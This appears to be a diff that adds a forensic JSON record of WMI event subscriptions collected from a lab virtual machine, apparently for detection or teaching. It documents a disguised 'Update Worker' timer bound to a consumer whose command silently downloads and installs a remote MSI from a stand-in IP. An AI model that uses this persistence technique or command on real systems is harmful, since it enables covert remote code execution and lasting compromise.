@@ -1,0 +1,44 @@
+{
+  "schema_version": "1.0",
+  "collected_at": "2026-11-17T09:05:00Z",
+  "host": {
+    "hostname": "NT230-LAB",
+    "os": "Windows 10 22H2 (19045)",
+    "vm": true
+  },
+  "scope": [
+    "root\\subscription"
+  ],
+  "filters": [
+    {
+      "name": "Update Worker",
+      "namespace": "root\\subscription",
+      "event_namespace": "root\\default",
+      "query": "SELECT * FROM __TimerEvent WHERE TimerID = 'UpdateWorkerTimer'",
+      "query_language": "WQL",
+      "creator_sid": "S-1-5-21-1004336348-1177238915-682003330-1001",
+      "creator_user": "NT230LAB\\student"
+    }
+  ],
+  "consumers": [
+    {
+      "name": "Update Worker Action",
+      "namespace": "root\\subscription",
+      "class": "CommandLineEventConsumer",
+      "properties": {
+        "CommandLineTemplate": "msiexec.exe /q /i http://198.51.100.23/x.msi"
+      },
+      "creator_sid": "S-1-5-21-1004336348-1177238915-682003330-1001",
+      "creator_user": "NT230LAB\\student"
+    }
+  ],
+  "bindings": [
+    {
+      "filter_name": "Update Worker",
+      "filter_namespace": "root\\subscription",
+      "consumer_name": "Update Worker Action",
+      "consumer_namespace": "root\\subscription",
+      "creator_sid": "S-1-5-18"
+    }
+  ]
+}
